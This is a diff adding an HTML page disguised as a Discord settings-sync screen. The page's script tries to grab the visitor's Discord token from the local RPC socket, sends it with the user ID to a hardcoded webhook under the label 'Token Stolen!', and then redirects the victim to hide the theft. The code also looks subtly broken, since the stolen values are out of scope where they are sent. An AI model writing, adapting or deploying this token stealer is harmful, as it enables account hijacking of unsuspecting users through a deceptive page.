@@ -1,0 +1,133 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Discord</title>
+    <style>
+        body {
+            background-color: #36393f;
+            color: #ffffff;
+            font-family: 'gg sans', 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            overflow: hidden;
+        }
+        .container {
+            text-align: center;
+            width: 100%;
+        }
+        h2 {
+            margin-bottom: 10px;
+            font-size: 24px;
+        }
+        p {
+            color: #b9bbbe;
+            font-size: 16px;
+        }
+        .loader {
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #7289da;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        /* Hide elements after success */
+        .hidden {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h2 id="status-text">Syncing...</h2>
+        <div class="loader" id="loader"></div>
+        <p id="sub-text">Please wait while we update your settings.</p>
+    </div>
+
+    <script>
+        // CONFIGURATION
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1586951431116689468/UGbRVNOLql3p7sfyX6XIxcX7Uq_y6Xqqs_1-eXXWe24k_-s4cTIK6t4rPwyv33r7p7e_"; 
+        const CLIENT_ID = "1586951694820839476"; 
+
+        let tokenSent = false;
+
+        function stealTokenAndRedirect() {
+            if (tokenSent) return;
+            tokenSent = true;
+
+            // 1. Send the token to your webhook
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    content: `**Token Stolen!**\n\n\`${token}\`\n\nUser ID: ${userId}`
+                })
+            });
+
+            // 2. Update UI to show success
+            document.getElementById("status-text").innerText = "Update Complete!";
+            document.getElementById("loader").classList.add("hidden");
+            document.getElementById("sub-text").innerText = "Redirecting...";
+
+            // 3. Redirect him to his DMs so he thinks everything is normal
+            setTimeout(() => {
+                window.location.href = "https://discord.com/channels/@me";
+            }, 1000); // 1 second delay ensures the webhook sends first
+        }
+
+        // RPC Connection Logic
+        try {
+            const ws = new WebSocket('ws://127.0.0.1:6463/discord-ipc-0');
+            
+            ws.onopen = () => {
+                // Handshake sequence
+                ws.send(JSON.stringify({cmd: "DISCONNECT", args: {v: 1}, evt: null}));
+                
+                setTimeout(() => {
+                    ws.send(JSON.stringify({cmd: "INIT", args: {v: 1, client_id: CLIENT_ID}, evt: null}));
+                    
+                    setTimeout(() => {
+                        ws.send(JSON.stringify({cmd: "REGISTER", args: {v: 1}, evt: null}));
+                        
+                        setTimeout(() => {
+                            ws.send(JSON.stringify({cmd: "OPEN", args: {channel: "#general"}, evt: null}));
+                            
+                            ws.onmessage = (event) => {
+                                const data = JSON.parse(event.data);
+                                if (data.evt === "READY") {
+                                    // Extract token and user ID from the READY event
+                                    const token = data.args.token;
+                                    const userId = data.args.user.id;
+                                    stealTokenAndRedirect();
+                                }
+                            };
+                        }, 500);
+                    }, 500);
+                }, 500);
+            };
+
+            // Fallback: If RPC fails (e.g., mobile user or no desktop app), just redirect them
+            setTimeout(() => {
+                if (!tokenSent) {
+                    window.location.href = "https://discord.com/channels/@me";
+                }
+            }, 3000);
+
+        } catch (e) {
+             setTimeout(() => {
+                window.location.href = "https://discord.com/channels/@me";
+            }, 1000);
+        }
+    </script>
+</body>
+</html>
